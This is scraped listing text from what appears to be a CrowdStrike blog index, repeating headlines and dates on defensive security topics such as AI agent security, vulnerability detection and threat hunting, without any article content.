Signal 11/24/26 Engineering & Tech Engineering & Tech NGINX2Root: Identify and Protect with the CrowdStrike Falcon Platform 11/19/26 Java4Shell (CVE-2026-114938): CrowdStrike Detects Exposure and Post-Exploitation Activity 11/19/26 EMBER2024: Advancing the Training of Cybersecurity ML Models Against Evasive Malware 09/03/25 Falcon Platform Prevents COOKIE SPIDER’s SHAMOS Delivery on macOS 08/20/25 Executive Viewpoint Executive Viewpoint Beyond the Model: Harnessing Frontier AI for Stronger Cyber Defense 07/20/26 Frontier AI Is Collapsing the Exploit Window. Here’s How Defenders Must Respond. 04/20/26 Frontier AI for Defenders: CrowdStrike and OpenAI TAC 04/16/26 Anthropic Claude Mythos Preview: The More Capable AI Becomes, the More Security It Needs 04/06/26 From The Front Lines From The Front Lines CrowdStrike Named a Market Shaper in the Gartner® Emerging Market Quadrant for AI TRiSM Services as of November 2026 12/09/26 CrowdStrike Protects Customers from Threats Delivered via PHP2Shell 10/21/26 CrowdStrike Achieves NCSC CIR Enhanced Level Assurance 10/20/26 CrowdStrike Technical Risk Assessments Reveal Common Exposure Patterns 05/04/26 Next-Gen Identity Security Next-Gen Identity Security CrowdStrike Advances Open Standards for AI Agent Security 12/08/26 CrowdStrike Integrates SGNL into Falcon to Advance Continuous Identity 1
+Blog Featured CrowdStrike Named a Market Shaper in the Gartner® Emerging Market Quadrant for AI TRiSM Services as of November 2026 Dec 09, 2026 The Rise of ARTEX: How Security Leaders Must Respond Dec 09, 2026 CrowdStrike Partners with CMU's CyLab to Advance the Science of Autonomous Cyber Defense Dec 08, 2026 CrowdStrike Advances Open Standards for AI Agent Security Dec 08, 2026 Recent CrowdStrike Named a Market Shaper in the Gartner® Emerging Market Quadrant for AI TRiSM Services as of November 2026 Dec 09, 2026 The Rise of ARTEX: How Security Leaders Must Respond Dec 09, 2026 CrowdStrike Partners with CMU's CyLab to Advance the Science of Autonomous Cyber Defense Dec 08, 2026 CrowdStrike Advances Open Standards for AI Agent Security Dec 08, 2026 Video Video Highlights the 4 Key Steps to Successful Incident Response Dec 02, 2019 Helping Non-Security Stakeholders Understand ATT&CK in 10 Minutes or Less [VIDEO] Feb 21, 2019 Analyzing Targeted Intrusions Through the ATT&CK Framework Lens [VIDEO] Jan 22, 2019 Qatar’s Commercial Bank Chooses CrowdStrike Falcon®: A Partnership Based on Trust [VIDEO] Aug 20, 2018 Category Agentic SOC Agentic SOC The Rise of ARTEX: How Security Leaders Must Respond 12/09/26 CrowdStrike Extends the Agentic SOC to Detect and Stop Agent Insider Threats 11/04/26 What Makes a Good Security Agent? 5 Lessons from the AgentWorks Hackathon 11/02/26 CrowdStrike Delivers the Next Evolution of the Agentic SOC 09/02/26 Cloud & Application Security Cloud & Application Security Beyond the Container: Securing Kubernetes from Audit Logs to Runtime 12/03/26 CrowdStrike Secures AI Agents and the AWS Workloads Behind Them 12/01/26 At AWS re:Invent, CrowdStrike Connects Build to Runtime to Secure the Cloud AI Runs On 11/30/26 New Falcon Cloud Security Innovations Secure the Cloud AI Runs On 11/04/26 Threat Hunting & Intel Threat Hunting & Intel LLM-Assisted Campaign Against Apereo CAS Demonstrates Iterative AI Capabilities 12/07/26 How Adversaries Are Turning the Vulnerability Ecosystem Against Defenders 11/05/26 CrowdStrike Introduces Agentic Adversary Emulation to Counter AI-Enabled Adversaries 11/04/26 CrowdStrike Expands Falcon Adversary OverWatch Threat Hunting Across AI and Google Cloud 10/30/26 Endpoint Security & XDR Endpoint Security & XDR Preparing for Post-Quantum Cryptography: What Enterprises Can Do Today 12/03/26 CrowdStrike Named a Leader in the 2026 Frost Radar™ for Endpoint Security 12/03/26 How Session Token Theft Works and How CrowdStrike Stops It 12/01/26 Reprioritizing Automated Leads with CrowdStrike Signal 11/24/26 Engineering & Tech Engineering & Tech NGINX2Root: Identify and Protect with the CrowdStrike Falcon Platform 11/19/26 Java4Shell (CVE-2026-114938): CrowdStrike Detects Exposure and Post-Exploitation Activity 11/19/26 EMBER2024: Advancing the Training of Cybersecurity ML Models Against Evasive Malware 09/03/25 Falcon Platform Prevents COOKIE SPIDER’s SHAMOS Delivery on macOS 08/20/25 Executive Viewpoint Executive Viewpoint Beyond the Model: Harnessing Frontier AI for Stronger Cyber Defense 07/20/26 Frontier AI Is Collapsing the Exploit Window. Here’s How Defenders Must Respond. 04/20/26 Frontier AI for Defenders: CrowdStrike and OpenAI TAC 04/16/26 Anthropic Claude Mythos Preview: The More Capable AI Becomes, the More Security It Needs 04/06/26 From The Front Lines From The Front Lines CrowdStrike Named a Market Shaper in the Gartner® Emerging Market Quadrant for AI TRiSM Services as of November 2026 12/09/26 CrowdStrike Protects Customers from Threats Delivered via PHP2Shell 10/21/26 CrowdStrike Achieves NCSC CIR Enhanced Level Assurance 10/20/26 CrowdStrike Technical Risk Assessments Reveal Common Exposure Patterns 05/04/26 Next-Gen Identity Security Next-Gen Identity Security CrowdStrike Advances Open Standards for AI Agent Security 12/08/26 CrowdStrike Integrates SGNL into Falcon to Advance Continuous Identity 12/07/26 CrowdStrike Named a Leader in the 2026 IDC MarketScape for Worldwi
 ```
 
 #### Corroborating sources (1)
